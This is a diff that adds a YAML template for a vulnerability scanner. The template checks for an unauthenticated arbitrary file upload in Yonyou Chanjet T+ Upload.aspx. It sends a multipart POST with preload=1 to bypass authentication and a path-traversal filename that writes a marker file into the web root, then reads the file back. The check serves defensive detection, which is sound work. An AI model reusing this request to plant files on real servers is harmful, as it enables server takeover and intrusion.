@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3157
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /tplus/SM/SetupAccount/Upload.aspx?preload=1
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryVXR9biLu'
+    PostData: "------WebKitFormBoundaryVXR9biLu\r\nContent-Disposition: form-data; name=\"File1\";filename=\"../../../../../../../Program Files (x86)/Chanjet/TPlusStd/WebSite/.r14chk.txt\"\r\nContent-Type: image/jpeg\r\n\r\ntsstest123\r\n------WebKitFormBoundaryVXR9biLu--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /.r14chk.txt
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友-畅捷通T+ Upload.aspx 任意文件上传漏洞
+    Description: |-
+      用友 畅捷通T+ Upload.aspx接口存在任意文件上传漏洞，攻击者通过 preload 参数绕过身份验证进行文件上传，控制服务器
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文 PoC：filename 携带 ../ 穿越写入 TPlus WebSite 目录（原文写 1.txt 内容 1 后回读），同机制写 .r14chk.txt 回读唯一标记；preload=1 绕过鉴权为公知利用特征
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app="畅捷通-TPlus"
+  en:
+    Name: Yonyou Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/onw2gp
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
